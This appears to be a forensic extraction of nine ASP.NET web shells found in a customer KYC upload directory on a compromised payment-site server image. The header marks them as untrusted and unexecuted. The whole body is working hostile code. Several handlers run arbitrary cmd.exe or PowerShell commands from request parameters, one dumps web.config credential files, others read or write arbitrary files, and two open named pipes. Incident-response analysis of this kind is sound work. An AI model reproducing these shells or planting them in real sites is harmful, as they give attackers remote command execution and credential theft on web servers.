@@ -1,0 +1,157 @@
+# web01 ASP.NET web shells dropped under C:\inetpub\mizanpay\uploads\kyc\CUS-777777\
+# Source: osdisk-web01.vhd (read-only). Untrusted attacker code — NOT executed. Secrets redacted.
+
+===== y.ASHX  (293 B, sha256 873d2c1969349afd6d04c4f1ba50a8983ac3321feb10cebee7addd9adefeee0a) =====
+<%@ WebHandler Language="C#" Class="H" %>
+using System; using System.Web;
+public class H : IHttpHandler {
+  public void ProcessRequest(HttpContext c){ c.Response.ContentType="text/plain"; c.Response.Write("OK-EXEC "+Environment.UserName); }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== r.ASHX  (570 B, sha256 3b2c515793903764671dadeb7b4c9032d2e329bdae0d5d0b1f372cbe55fe9453) =====
+<%@ WebHandler Language="C#" Class="H" %>
+using System; using System.Web; using System.IO;
+public class H : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string[] ps={@"C:\inetpub\mizanpay\web.config",@"C:\inetpub\mizanpay\bin\web.config"};
+    foreach(string p in ps){ c.Response.Write("===== "+p+"\n"); try{ c.Response.Write(File.ReadAllText(p)); }catch(Exception e){ c.Response.Write("ERR "+e.GetType().Name+" "+e.Message); } c.Response.Write("\n"); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== s.ASHX  (1017 B, sha256 bef6ad9e67758f2f73a0ace09d3c56bb9904b49fd2f4ada8ba35e91862e73f6a) =====
+<%@ WebHandler Language="C#" Class="X" %>
+using System; using System.Web; using System.Diagnostics; using System.Text;
+public class X : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string cmd=c.Request["c"]; string mode=c.Request["m"];
+    try{
+      ProcessStartInfo pi=new ProcessStartInfo();
+      if(mode=="ps"){ pi.FileName="powershell.exe"; pi.Arguments="-NonInteractive -ExecutionPolicy Bypass -Command \""+cmd+"\""; }
+      else { pi.FileName="cmd.exe"; pi.Arguments="/c "+cmd; }
+      pi.RedirectStandardOutput=true; pi.RedirectStandardError=true; pi.UseShellExecute=false;
+      Process p=Process.Start(pi);
+      StringBuilder sb=new StringBuilder();
+      sb.Append(p.StandardOutput.ReadToEnd()); sb.Append(p.StandardError.ReadToEnd());
+      p.WaitForExit(120000);
+      c.Response.Write(sb.ToString());
+    }catch(Exception e){ c.Response.Write("ERR "+e.GetType().Name+" "+e.Message); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== put.ASHX  (564 B, sha256 4f751ecdc2df9c70b8d39ecb9b0b1b74330d70aa786953f8e9d785d51ad33187) =====
+<%@ WebHandler Language="C#" Class="P" %>
+using System; using System.Web; using System.IO;
+public class P : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string p=c.Request.QueryString["p"];
+    if(p==null){c.Response.Write("need p");return;}
+    try{ using(Stream s=c.Request.InputStream) using(FileStream f=File.Create(p)){ s.CopyTo(f); f.Flush(); c.Response.Write("OK "+f.Length);} }
+    catch(Exception e){ c.Response.Write("ERR "+e.Message); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== sh.ASHX  (821 B, sha256 044fb053091045520fa28e40f0d0579072a4bdbb3806ad3b840396b72e9f5bf5) =====
+<%@ WebHandler Language="C#" Class="H" %>
+using System; using System.Web; using System.Diagnostics;
+public class H : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string cmd = c.Request.QueryString["c"] ?? "whoami";
+    try {
+      ProcessStartInfo pi = new ProcessStartInfo("cmd.exe");
+      pi.Arguments = "/c " + cmd + " 2>&1";
+      pi.RedirectStandardOutput=true; pi.RedirectStandardError=true; pi.UseShellExecute=false;
+      Process p = Process.Start(pi);
+      string o = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+      p.WaitForExit(20000);
+      c.Response.Write(o);
+      c.Response.Write("\n[EXIT]"+p.ExitCode);
+    } catch(Exception e){ c.Response.Write("ERR "+e.Message); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== e.ASHX  (868 B, sha256 270f43eca66efc9333a9d8fb34707f0edd21bad8b9b7e494dc13c24fd157380c) =====
+<%@ WebHandler Language="C#" Class="H" %>
+using System; using System.Web; using System.IO; using System.Diagnostics;
+public class H : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string cmd=c.Request.Form["c"]; if(string.IsNullOrEmpty(cmd)) cmd=c.Request["c"];
+    if(string.IsNullOrEmpty(cmd)){ c.Response.Write("need c"); return; }
+    try{
+      var p=new Process(); p.StartInfo.FileName="cmd.exe"; p.StartInfo.Arguments="/c "+cmd;
+      p.StartInfo.RedirectStandardOutput=true; p.StartInfo.RedirectStandardError=true; p.StartInfo.UseShellExecute=false;
+      p.Start(); string o=p.StandardOutput.ReadToEnd()+p.StandardError.ReadToEnd(); p.WaitForExit(15000);
+      c.Response.Write(o);
+    }catch(Exception e){ c.Response.Write("EX "+e.Message); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== f.ASHX  (561 B, sha256 c9c51c0e369269101148902046ef99b8d5cb1c8b25ac8328c46248316b3c0e17) =====
+<%@ WebHandler Language="C#" Class="H" %>
+using System; using System.Web; using System.IO;
+public class H : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    string p=c.Request["p"]; if(string.IsNullOrEmpty(p)){ c.Response.Write("need p"); return; }
+    try{ byte[] b=File.ReadAllBytes(p); c.Response.ContentType="application/octet-stream"; c.Response.AddHeader("Content-Length",b.Length.ToString()); c.Response.BinaryWrite(b); }
+    catch(Exception e){ c.Response.Write("EX "+e.Message); }
+  }
+  public bool IsReusable { get { return true; } }
+}
+
+
+===== srv.ASHX  (776 B, sha256 de99deb25c4271ce8ea116911aa14c4ae8e13570f3c63e467fd96c29030f9ab9) =====
+<%@ WebHandler Language="C#" Class="S" %>
+using System; using System.IO; using System.IO.Pipes; using System.Web;
+public class S : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string n=c.Request.QueryString["n"]??"t2";
+    var s = new NamedPipeServerStream(n, PipeDirection.InOut, 1, PipeTransmissionMode.Byte, PipeOptions.Asynchronous);
+    c.Response.Write("listening\n"); c.Response.Flush();
+    var t = s.WaitForConnectionAsync();
+    bool ok=t.Wait(12000);
+    c.Response.Write("connected="+ok+"\n");
+    if(ok){ var sw=new StreamWriter(s); sw.AutoFlush=true; sw.WriteLine("hello"); var sr=new StreamReader(s); c.Response.Write("read="+sr.ReadLine()+"\n"); }
+  }
+  public bool IsReusable {get {return true;}}
+}
+
+
+===== srv2.ASHX  (930 B, sha256 05fcc130e17c2176cf3f60f4e0fa25618608fe39ef1c0a671857be43d5b0432d) =====
+<%@ WebHandler Language="C#" Class="S" %>
+using System; using System.IO; using System.IO.Pipes; using System.Web;
+public class S : IHttpHandler {
+  public void ProcessRequest(HttpContext c){
+    c.Response.ContentType="text/plain";
+    string n=c.Request.QueryString["n"]??"t2";
+    NamedPipeServerStream s=null;
+    try{
+      s = new NamedPipeServerStream(n, PipeDirection.InOut, 5, PipeTransmissionMode.Byte, PipeOptions.Asynchronous);
+      c.Response.Write("listening\n"); c.Response.Flush();
+      var t = s.WaitForConnectionAsync();
+      bool ok=t.Wait(12000);
+      c.Response.Write("connected="+ok+"\n");
+      if(ok){ var sw=new StreamWriter(s); sw.AutoFlush=true; sw.WriteLine("hello"); var sr=new StreamReader(s); c.Response.Write("read="+sr.ReadLine()+"\n"); }
+    } catch(Exception e){ c.Response.Write("EX "+e.Message); }
+    finally{ if(s!=null) s.Dispose(); }
+  }
+  public bool IsReusable {get {return true;}}
+}
+
+
